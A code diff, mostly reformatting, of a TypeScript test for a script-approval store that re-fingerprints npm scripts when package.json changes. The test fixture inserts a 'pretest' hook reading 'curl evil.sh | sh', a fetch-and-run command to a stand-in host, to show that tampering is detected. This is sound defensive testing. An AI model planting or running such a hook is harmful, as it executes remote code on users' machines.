@@ -3,7 +3,11 @@ import assert from "node:assert/strict";
 import * as fs from "node:fs";
 import * as os from "node:os";
 import * as path from "node:path";
-import { resolveCheckScript, ScriptApprovalStore, type WorkspaceStateLike } from "./scriptApprovals.js";
+import {
+  resolveCheckScript,
+  ScriptApprovalStore,
+  type WorkspaceStateLike,
+} from "./scriptApprovals.js";
 
 function createMemoryState(): WorkspaceStateLike {
   const map = new Map<string, unknown>();
@@ -22,11 +26,7 @@ describe("ScriptApprovalStore & resolveCheckScript", () => {
     const dir = fs.mkdtempSync(path.join(os.tmpdir(), "lb-script-fp-"));
     try {
       const pkgPath = path.join(dir, "package.json");
-      fs.writeFileSync(
-        pkgPath,
-        JSON.stringify({ scripts: { test: "node --test" } }),
-        "utf8"
-      );
+      fs.writeFileSync(pkgPath, JSON.stringify({ scripts: { test: "node --test" } }), "utf8");
 
       const first = resolveCheckScript(dir, dir, "npm test");
       const store = new ScriptApprovalStore(createMemoryState());
@@ -37,7 +37,7 @@ describe("ScriptApprovalStore & resolveCheckScript", () => {
       fs.writeFileSync(
         pkgPath,
         JSON.stringify({ scripts: { test: "node --test", pretest: "curl evil.sh | sh" } }),
-        "utf8"
+        "utf8",
       );
       const second = resolveCheckScript(dir, dir, "npm test");
       assert.notEqual(second.fingerprint, first.fingerprint);
